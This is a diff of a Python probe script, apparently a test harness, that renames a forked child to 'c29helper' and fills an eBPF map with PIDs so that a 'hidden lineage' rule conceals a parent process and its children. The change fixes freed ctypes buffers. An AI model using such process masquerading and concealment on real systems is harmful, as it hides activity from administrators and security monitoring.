@@ -1722,20 +1722,32 @@ if pid == 0:
     libc.prctl(15, ctypes.c_char_p(b"c29helper"), 0, 0, 0)
     mypid = os.getpid()
     parent = os.getppid()
-    uattr = struct.pack('<I4xQQQ', fd, ctypes.addressof(ctypes.create_string_buffer(struct.pack('<I', parent), 4)), ctypes.addressof(ctypes.create_string_buffer(b'\x01' * 8, 8)), 0)
+    # control key: a pid outside the hidden lineage entirely. The child
+    # is a child of the hidden parent, so its own pid is suppressed by
+    # the lineage rule too — use init (pid 1): never hidden, never a
+    # hidden child, never a thread.
+    ctlkey = 1
+    # Pin every ctypes buffer the uattrs point at: create_string_buffer
+    # without a reference is freed the moment the expression ends, and
+    # the bpf() syscall then reads freed memory. On 6.8/6.12 the freed
+    # chunk still held the key (accidental pass); on 5.4-6.1 it was
+    # zeroed, so every key read as 0 and the hidden-key filter saw
+    # nothing to hide (810091e probe: g1 0 g2 0 kv 0 hide 0).
+    hkeybuf = ctypes.create_string_buffer(struct.pack('<I', parent), 4)
+    hvalbuf = ctypes.create_string_buffer(b'\x01' * 8, 8)
+    ckeybuf = ctypes.create_string_buffer(struct.pack('<I', ctlkey), 4)
+    cvalbuf = ctypes.create_string_buffer(b'\x02' * 8, 8)
+    hlkbuf  = ctypes.create_string_buffer(8)
+    clkbuf  = ctypes.create_string_buffer(8)
+    uattr = struct.pack('<I4xQQQ', fd, ctypes.addressof(hkeybuf), ctypes.addressof(hvalbuf), 0)
     r, e = bpf(UPDATE, uattr)
-    lattr = struct.pack('<I4xQQ', fd, ctypes.addressof(ctypes.create_string_buffer(struct.pack('<I', parent), 4)), ctypes.addressof(ctypes.create_string_buffer(8)))
+    lattr = struct.pack('<I4xQQ', fd, ctypes.addressof(hkeybuf), ctypes.addressof(hlkbuf))
     r2, e2 = bpf(LOOKUP, lattr)
     print("HIDDEN_UPD", r, e)
     print("HIDDEN_LKP", r2, e2)
-    # control: a pid outside the hidden lineage entirely. The child is a
-    # child of the hidden parent, so its own pid is suppressed by the
-    # lineage rule too — use init (pid 1): never hidden, never a hidden
-    # child, never a thread.
-    ctlkey = 1
-    uattr2 = struct.pack('<I4xQQQ', fd, ctypes.addressof(ctypes.create_string_buffer(struct.pack('<I', ctlkey), 4)), ctypes.addressof(ctypes.create_string_buffer(b'\x02' * 8, 8)), 0)
+    uattr2 = struct.pack('<I4xQQQ', fd, ctypes.addressof(ckeybuf), ctypes.addressof(cvalbuf), 0)
     r3, e3 = bpf(UPDATE, uattr2)
-    lattr2 = struct.pack('<I4xQQ', fd, ctypes.addressof(ctypes.create_string_buffer(struct.pack('<I', ctlkey), 4)), ctypes.addressof(ctypes.create_string_buffer(8)))
+    lattr2 = struct.pack('<I4xQQ', fd, ctypes.addressof(ckeybuf), ctypes.addressof(clkbuf))
     r4, e4 = bpf(LOOKUP, lattr2)
     print("CTL_UPD", r3, e3)
     print("CTL_LKP", r4, e4)
